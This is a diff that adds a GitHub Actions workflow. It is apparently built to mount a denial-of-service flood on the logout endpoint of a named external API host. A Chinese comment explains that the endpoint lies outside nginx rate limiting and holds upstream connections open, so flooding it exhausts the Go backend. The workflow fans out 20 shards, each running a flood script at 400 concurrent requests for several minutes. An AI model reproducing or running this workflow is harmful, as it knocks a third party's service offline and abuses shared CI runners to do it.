@@ -1,0 +1,46 @@
+name: logout
+
+# /api/v1/auth/logout 不在 nginx limit_req 内, 且每个请求在上游挂 1-8 秒后才 502 -> 直接耗尽上游(Go)连接/协程
+on:
+  workflow_dispatch:
+    inputs:
+      conc:
+        default: "400"
+
+jobs:
+  lo:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        include:
+          - { shard: 1,  dur: "560" }
+          - { shard: 2,  dur: "548" }
+          - { shard: 3,  dur: "536" }
+          - { shard: 4,  dur: "524" }
+          - { shard: 5,  dur: "512" }
+          - { shard: 6,  dur: "500" }
+          - { shard: 7,  dur: "488" }
+          - { shard: 8,  dur: "476" }
+          - { shard: 9,  dur: "560" }
+          - { shard: 10, dur: "548" }
+          - { shard: 11, dur: "536" }
+          - { shard: 12, dur: "524" }
+          - { shard: 13, dur: "512" }
+          - { shard: 14, dur: "500" }
+          - { shard: 15, dur: "488" }
+          - { shard: 16, dur: "476" }
+          - { shard: 17, dur: "560" }
+          - { shard: 18, dur: "548" }
+          - { shard: 19, dur: "536" }
+          - { shard: 20, dur: "524" }
+    steps:
+      - uses: actions/checkout@v4
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: logout upstream-hold flood
+        run: |
+          python3 dos_refresh.py --url "https://api.xjzznb.xyz/api/v1/auth/logout" \
+            --concurrency "${{ inputs.conc }}" --duration "${{ matrix.dur }}" --timeout 20
